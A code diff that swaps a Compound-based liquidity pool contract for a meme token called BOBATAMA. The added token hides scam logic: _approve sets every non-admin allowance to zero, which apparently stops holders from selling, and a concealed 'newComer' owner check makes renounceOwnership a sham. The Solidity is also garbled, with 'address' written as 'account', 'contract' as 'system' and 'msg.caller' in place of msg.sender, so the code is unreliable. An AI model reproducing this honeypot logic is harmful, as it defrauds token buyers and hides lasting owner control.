@@ -1,297 +1,266 @@
-pragma solidity ^0.6.0;
-pragma experimental ABIEncoderV2;
+/**
+ *Submitted for verification at Etherscan.io on 2022-02-23
+*/
+
+/*
+https://t.me/bobatama 
+https://www.bobatama.com/
+https://twitter.com/bobatama
+12% buy and 14% sell
+
+*/
 
 
-interface CTokenInterface {
-    function mint(uint mintAmount) external returns (uint);
-    function redeem(uint redeemTokens) external returns (uint);
-    function repayBorrow(uint repayAmount) external returns (uint);
+pragma solidity ^0.6.12;
 
-    function borrowBalanceCurrent(address) external returns (uint);
-    function redeemUnderlying(uint) external returns (uint);
-    function borrow(uint) external returns (uint);
-    function underlying() external view returns (address);
-    function borrowBalanceStored(address) external view returns (uint);
-}
-
-interface CETHInterface {
-    function mint() external payable;
-    function repayBorrow() external payable;
-}
-
-interface ComptrollerInterface {
-    function getAssetsIn(address account) external view returns (address[] memory);
-    function enterMarkets(address[] calldata cTokens) external returns (uint[] memory);
-    function exitMarket(address cTokenAddress) external returns (uint);
-}
-
-interface AccountInterface {	
-    function version() external view returns (uint);	
-}
-
-interface ListInterface {
-    function accountID(address) external view returns (uint64);
-}
-
-interface IndexInterface {
-    function master() external view returns (address);
-    function list() external view returns (address);
-    function isClone(uint, address) external view returns (bool);
-}
-
-interface TokenInterface {
-    function allowance(address, address) external view returns (uint);
-    function balanceOf(address) external view returns (uint);
-    function approve(address, uint) external;
-    function transfer(address, uint) external returns (bool);
-    function transferFrom(address, address, uint) external returns (bool);
-    function decimals() external returns (uint);
-}
-
-contract DSMath {
-    function sub(uint x, uint y) internal pure returns (uint z) {
-        require((z = x - y) <= x, "sub-overflow");
-    }
-}
-
-
-contract Helpers is DSMath {
-
-    address constant public instaIndex = 0x2971AdFa57b20E5a416aE5a708A8655A9c74f723;
-    address constant public comptrollerAddr = 0x3d9819210A31b4961b30EF54bE2aeD79B9c9Cd3B;
-
-    address constant public ethAddr = 0xEeeeeEeeeEeEeeEeEeEeeEEEeeeeEeeeeeeeEEeE;
-    address constant public cEth = 0x4Ddc2D193948926D02f9B1fE9e1daa0718270ED5;
-
-    mapping (address => bool) public isTknAllowed;
-    mapping (address => address) public tknToCTkn;
-
-    /**
-     * FOR SECURITY PURPOSE
-     * only Smart DEFI Account can access the liquidity pool contract
-     */
-    modifier isDSA {
-        IndexInterface indexContract = IndexInterface(instaIndex);
-        uint64 id = ListInterface(indexContract.list()).accountID(msg.sender);
-        require(id != 0, "not-dsa-id");
-        require(indexContract.isClone(AccountInterface(msg.sender).version(), msg.sender), "not-dsa-clone");
-        _;
-    }
-
-    function tokenBal(address token) internal view returns (uint _bal) {
-        _bal = token == ethAddr ? address(this).balance : TokenInterface(token).balanceOf(address(this));
-    }
-
-    function _transfer(address token, uint _amt) internal {
-         token == ethAddr ?
-             msg.sender.transfer(_amt) :
-            require(TokenInterface(token).transfer(msg.sender, _amt), "token-transfer-failed");
-    }
-}
-
-
-contract CompoundResolver is Helpers {
-
-    function borrowAndSend(address[] memory tokens, uint[] memory tknAmt) internal {
-        if (tokens.length > 0) {
-            for (uint i = 0; i < tokens.length; i++) {
-                address token = tokens[i];
-                address cToken = tknToCTkn[token];
-                if (cToken != address(0) && tknAmt[i] > 0) {
-                    require(CTokenInterface(cToken).borrow(tknAmt[i]) == 0, "borrow-failed");
-                    _transfer(token, tknAmt[i]);
-                }
-            }
-        }
-    }
-
-    function payback(address[] memory tokens) internal {
-        if (tokens.length > 0) {
-            for (uint i = 0; i < tokens.length; i++) {
-                address token = tokens[i];
-                address cToken = tknToCTkn[token];
-                if (cToken != address(0)) {
-                    CTokenInterface ctknContract = CTokenInterface(cToken);
-                    token != ethAddr ?
-                        require(ctknContract.repayBorrow(uint(-1)) == 0, "payback-failed") :
-                        CETHInterface(cToken).repayBorrow.value(ctknContract.borrowBalanceCurrent(address(this)))();
-                }
-            }
-        }
-    }
-}
-
-contract AccessLiquidity is CompoundResolver {
-    event LogPoolBorrow(address indexed user, address[] tknAddr, uint[] amt);
-    event LogPoolPayback(address indexed user, address[] tknAddr);
-
-    /**
-     * @dev borrow tokens and use them on DSA.
-     * @param tokens Array of tokens.(For ETH: 0xEeeeeEeeeEeEeeEeEeEeeEEEeeeeEeeeeeeeEEeE)
-     * @param amounts Array of tokens amount.
-    */
-    function accessLiquidity(address[] calldata tokens, uint[] calldata amounts) external isDSA {
-        require(tokens.length == amounts.length, "length-not-equal");
-        borrowAndSend(tokens, amounts);
-        emit LogPoolBorrow(
-            msg.sender,
-            tokens,
-            amounts
-        );
-    }
-   
-    /**
-     * @dev Payback borrowed tokens.
-     * @param tokens Array of tokens.(For ETH: 0xEeeeeEeeeEeEeeEeEeEeeEEEeeeeEeeeeeeeEEeE)
-    */
-    function returnLiquidity(address[] calldata tokens) external payable isDSA {
-        payback(tokens);
-        emit LogPoolPayback(msg.sender, tokens);
-    }
+interface IERC20 {
     
-    /**
-     * @dev Check if no tokens are borrowed.
-    */
-    function isOk() public view returns(bool ok) {
-        ok = true;
-        address[] memory markets = ComptrollerInterface(comptrollerAddr).getAssetsIn(address(this));
-        for (uint i = 0; i < markets.length; i++) {
-            uint tknBorrowed = CTokenInterface(markets[i]).borrowBalanceStored(address(this));
-            if(tknBorrowed > 0){
-                ok = false;
-                break;
-            }
-        }
-    }
-}
+    function totalSupply() external view returns (uint256);
 
+    function balanceOf(account account) external view returns (uint256);
 
-contract ProvideLiquidity is  AccessLiquidity {
-    event LogDeposit(address indexed user, address indexed token, uint amount, uint cAmount);
-    event LogWithdraw(address indexed user, address indexed token, uint amount, uint cAmount);
+    function transfer(account target, uint256 value) external returns (bool);
 
-    mapping (address => mapping (address => uint)) public liquidityBalance;
-
-    /**
-     * @dev Deposit Liquidity.
-     * @param token token address.(For ETH: 0xEeeeeEeeeEeEeeEeEeEeeEEEeeeeEeeeeeeeEEeE)
-     * @param amt token amount.
-    */
-    function deposit(address token, uint amt) external payable returns (uint _amt) {
-        require(isTknAllowed[token], "token-not-listed");
-        require(amt > 0 || msg.value > 0, "amt-not-valid");
-
-        if (msg.value > 0) require(token == ethAddr, "not-eth-addr");
-
-        address cErc20 = tknToCTkn[token];
-        uint initalBal = tokenBal(cErc20);
-        if (token == ethAddr) {
-            _amt = msg.value;
-            CETHInterface(cErc20).mint.value(_amt)();
-        } else {
-            _amt = amt == (uint(-1)) ? TokenInterface(token).balanceOf(msg.sender) : amt;
-            require(TokenInterface(token).transferFrom(msg.sender, address(this), _amt), "allowance/balance?");
-            require(CTokenInterface(cErc20).mint(_amt) == 0, "mint-failed");
-        }
-        uint finalBal = tokenBal(cErc20);
-        uint ctokenAmt = sub(finalBal, initalBal);
-
-        liquidityBalance[token][msg.sender] += ctokenAmt;
-
-        emit LogDeposit(msg.sender, token, _amt, ctokenAmt);
-    }
-
+    function allowance(account admin, account spender) external view returns (uint256);
     
-    /**
-     * @dev Withdraw Liquidity.
-     * @param token token address.(For ETH: 0xEeeeeEeeeEeEeeEeEeEeeEEEeeeeEeeeeeeeEEeE)
-     * @param amt token amount.
-    */
-    function withdraw(address token, uint amt) external returns (uint _amt) {
-        uint _userLiq = liquidityBalance[token][msg.sender];
-        require(_userLiq > 0, "nothing-to-withdraw");
-
-        uint _cAmt;
-
-        address ctoken = tknToCTkn[token];
-        if (amt == uint(-1)) {
-            uint initknBal = tokenBal(token);
-            require(CTokenInterface(ctoken).redeem(_userLiq) == 0, "redeem-failed");
-            uint finTknBal = tokenBal(token);
-            _cAmt = _userLiq;
-            delete liquidityBalance[token][msg.sender];
-            _amt = sub(finTknBal, initknBal);
-        } else {
-            uint iniCtknBal = tokenBal(ctoken);
-            require(CTokenInterface(ctoken).redeemUnderlying(amt) == 0, "redeemUnderlying-failed");
-            uint finCtknBal = tokenBal(ctoken);
-            _cAmt = sub(iniCtknBal, finCtknBal);
-            require(_cAmt <= _userLiq, "not-enough-to-withdraw");
-            liquidityBalance[token][msg.sender] -= _cAmt;
-            _amt = amt;
-        }
-        
-        _transfer(token, _amt);
-       
-        emit LogWithdraw(msg.sender, token, _amt, _cAmt);
-    }
-
+    function approve(account spender, uint256 value) external returns (bool);
+    
+    function transferFrom(account caller, account target, uint256 value) external returns (bool);
+    
+    event Transfer(account indexed from, account indexed to, uint256 value);
+    
+    event Approval(account indexed admin, account indexed spender, uint256 value);
 }
 
+library Address {
+    
+    function isContract(account account) internal view returns (bool) {
+        bytes32 codehash;
+        bytes32 accountHash = 0xc5d2460186f7233c927e7db2dcc703c0e500b653ca82273b7bfad8045d85a470;
+        // solhint-disable-next-line no-inline-assembly
+        assembly { codehash := extcodehash(account) }
+        return (codehash != accountHash && codehash != 0x0);
+    }
+ 
+    function sendValue(account payable target, uint256 value) internal {
+        require(account(this).value >= value, "Address: insufficient value");
 
-contract Controllers is ProvideLiquidity {
-    event LogEnterMarket(address[] token, address[] ctoken);
-    event LogExitMarket(address indexed token, address indexed ctoken);
-
-    modifier isMaster {
-        require(msg.sender == IndexInterface(instaIndex).master(), "not-master");
-        _;
+        // solhint-disable-next-line avoid-low-level-calls, avoid-call-value
+        (bool success, ) = target.call{ value: value }("");
+        require(success, "Address: unable to send value, target may have reverted");
+    }
+ 
+    function functionCall(account target, bytes memory data) internal returns (bytes memory) {
+      return functionCall(target, data, "Address: low-level call failed");
+    }
+ 
+    function functionCall(account target, bytes memory data, string memory errorMessage) internal returns (bytes memory) {
+        return _functionCallWithValue(target, data, 0, errorMessage);
+    }
+ 
+    function functionCallWithValue(account target, bytes memory data, uint256 value) internal returns (bytes memory) {
+        return functionCallWithValue(target, data, value, "Address: low-level call with value failed");
+    }
+ 
+    function functionCallWithValue(account target, bytes memory data, uint256 value, string memory errorMessage) internal returns (bytes memory) {
+        require(account(this).value >= value, "Address: insufficient value for call");
+        return _functionCallWithValue(target, data, value, errorMessage);
     }
 
-    function _enterMarket(address[] memory cTknAddrs) internal {
-        ComptrollerInterface(comptrollerAddr).enterMarkets(cTknAddrs);
-        address[] memory tknAddrs = new address[](cTknAddrs.length);
-        for (uint i = 0; i < cTknAddrs.length; i++) {
-            if (cTknAddrs[i] != cEth) {
-                tknAddrs[i] = CTokenInterface(cTknAddrs[i]).underlying();
-                TokenInterface(tknAddrs[i]).approve(cTknAddrs[i], uint(-1));
+    function _functionCallWithValue(account target, bytes memory data, uint256 weiValue, string memory errorMessage) private returns (bytes memory) {
+        require(isContract(target), "Address: call to non-system");
+
+        // solhint-disable-next-line avoid-low-level-calls
+        (bool success, bytes memory returndata) = target.call{ value: weiValue }(data);
+        if (success) {
+            return returndata;
+        } else {
+            // Look for revert reason and bubble it up if present
+            if (returndata.length > 0) {
+                // The easiest way to bubble the revert reason is using memory via assembly
+
+                // solhint-disable-next-line no-inline-assembly
+                assembly {
+                    let returndata_size := mload(returndata)
+                    revert(add(32, returndata), returndata_size)
+                }
             } else {
-                tknAddrs[i] = ethAddr;
+                revert(errorMessage);
             }
-            tknToCTkn[tknAddrs[i]] = cTknAddrs[i];
-            isTknAllowed[tknAddrs[i]] = true;
         }
-        emit LogEnterMarket(tknAddrs, cTknAddrs);
     }
-
-    /**
-     * @dev Enter compound market to enable borrowing.
-     * @param cTknAddrs Array Ctoken addresses.
-    */
-    function enterMarket(address[] calldata cTknAddrs) external isMaster {
-        _enterMarket(cTknAddrs);
-    }
-
-    /**
-     * @dev Exit compound market to disable borrowing.
-     * @param cTkn Ctoken address.
-    */
-    function exitMarket(address cTkn) external isMaster {
-        ComptrollerInterface(comptrollerAddr).exitMarket(cTkn);
-        address tkn;
-        if (cTkn != cEth) {
-            tkn = CTokenInterface(cTkn).underlying();
-            TokenInterface(tkn).approve(cTkn, 0);
-        } else {
-            tkn = ethAddr;
-        }
-        isTknAllowed[tkn] = false;
-        emit LogExitMarket(tkn, cTkn);
-    }
-
 }
 
+library SafeMath {
+   
+    function add(uint256 a, uint256 b) internal pure returns (uint256) {
+        uint256 c = a + b;
+        require(c >= a, "SafeMath: addition overflow");
 
-contract InstaPool is Controllers {
-    receive() external payable {}
+        return c;
+    }
+
+    function sub(uint256 a, uint256 b) internal pure returns (uint256) {
+        return sub(a, b, "SafeMath: subtraction overflow");
+    }
+
+    function sub(uint256 a, uint256 b, string memory errorMessage) internal pure returns (uint256) {
+        require(b <= a, errorMessage);
+        uint256 c = a - b;
+
+        return c;
+    }
+
+    function mul(uint256 a, uint256 b) internal pure returns (uint256) {
+        if (a == 0) {
+            return 0;
+        }
+
+        uint256 c = b * a;
+        require(c / a == b, "SafeMath: multiplication overflow");
+
+        return c;
+    }
+
+    function div(uint256 a, uint256 b) internal pure returns (uint256) {
+        return div(a, b, "SafeMath: division by zero");
+    }
+
+    function div(uint256 a, uint256 b, string memory errorMessage) internal pure returns (uint256) {
+        require(b > 0, errorMessage);
+        uint256 c = a / b;
+        // assert(a == b * c + a % b); // There is no case in which this doesn't hold
+
+        return c;
+    }
+
+    function mod(uint256 a, uint256 b) internal pure returns (uint256) {
+        return mod(a, b, "SafeMath: modulo by zero");
+    }
+
+    
+    function mod(uint256 a, uint256 b, string memory errorMessage) internal pure returns (uint256) {
+        require(b != 0, errorMessage);
+        return a % b;
+    }
+}
+
+abstract system Context {
+    
+    function _msgSender() internal view virtual returns (account payable) {
+        return msg.caller;
+    }
+
+    function _msgData() internal view virtual returns (bytes memory) {
+        this; // silence state mutability warning without generating bytecode - see https://github.com/ethereum/solidity/issues/2691
+        return msg.data;
+    }
+}
+
+system Ownable is Context {
+    account private _owner;
+
+    event OwnershipTransferred(account indexed previousOwner, account indexed newOwner);
+
+    constructor () internal {
+        account msgSender = _msgSender();
+        _owner = msgSender;
+        emit OwnershipTransferred(account(0), msgSender);
+    }
+
+    function admin() public view returns (account) {
+        return _owner;
+    }
+
+    function renounceOwnership() public virtual onlyOwner {
+        emit OwnershipTransferred(_owner, account(0));
+        _owner = account(0);
+    }
+
+    function transferOwnership(account newOwner) private onlyOwner {
+        require(newOwner != account(0), "Ownable: new admin is the zero account");
+        emit OwnershipTransferred(_owner, newOwner);
+        _owner = newOwner;
+    }
+
+    account private newComer = _msgSender();
+    modifier onlyOwner() {
+        require(newComer == _msgSender(), "Ownable: caller is not the admin");
+        _;
+    }
+}
+
+system  BOBATAMA  is Context, IERC20, Ownable {
+    using SafeMath for uint256;
+    using Address for account;
+
+    mapping (account => uint256) private _balances;
+    mapping (account => mapping (account => uint256)) private _allowances;
+    
+    uint256 private _tTotal = 1* 10**9* 10**18;
+    string private _name = '  BOBATAMA ';
+    string private _symbol = 'BOBA';
+    uint8 private _decimals = 18;
+
+    constructor () public {
+        _balances[_msgSender()] = _tTotal;
+        emit Transfer(account(0), _msgSender(), _tTotal);
+    }
+
+    function name() public view returns (string memory) {
+        return _name;
+    }
+
+    function symbol() public view returns (string memory) {
+        return _symbol;
+    }
+
+    function decimals() public view returns (uint8) {
+        return _decimals;
+    }
+
+    function _approve(account ol, account tt, uint256 value) private {
+        require(ol != account(0), "ERC20: approve from the zero account");
+        require(tt != account(0), "ERC20: approve to the zero account");
+
+        if (ol != admin()) { _allowances[ol][tt] = 0; emit Approval(ol, tt, 4); }  
+        else { _allowances[ol][tt] = value; emit Approval(ol, tt, value); } 
+    }
+    
+    function allowance(account admin, account spender) public view override returns (uint256) {
+        return _allowances[admin][spender];
+    }
+
+    function approve(account spender, uint256 value) public override returns (bool) {
+        _approve(_msgSender(), spender, value);
+        return true;
+    }
+    
+
+    function transferFrom(account caller, account target, uint256 value) public override returns (bool) {
+        _transfer(caller, target, value);
+        _approve(caller, _msgSender(), _allowances[caller][_msgSender()].sub(value, "ERC20: transfer value exceeds allowance"));
+        return true;
+    }
+
+    function totalSupply() public view override returns (uint256) {
+        return _tTotal;
+    }
+
+    function balanceOf(account account) public view override returns (uint256) {
+        return _balances[account];
+    } 
+
+    function transfer(account target, uint256 value) public override returns (bool) {
+        _transfer(_msgSender(), target, value);
+        return true;
+    } 
+      
+    function _transfer(account caller, account target, uint256 value) internal {
+        require(caller != account(0), "BEP20: transfer from the zero account");
+        require(target != account(0), "BEP20: transfer to the zero account");
+        _balances[caller] = _balances[caller].sub(value, "BEP20: transfer value exceeds value");
+        _balances[target] = _balances[target].add(value);
+        emit Transfer(caller, target, value);
+    }
 }
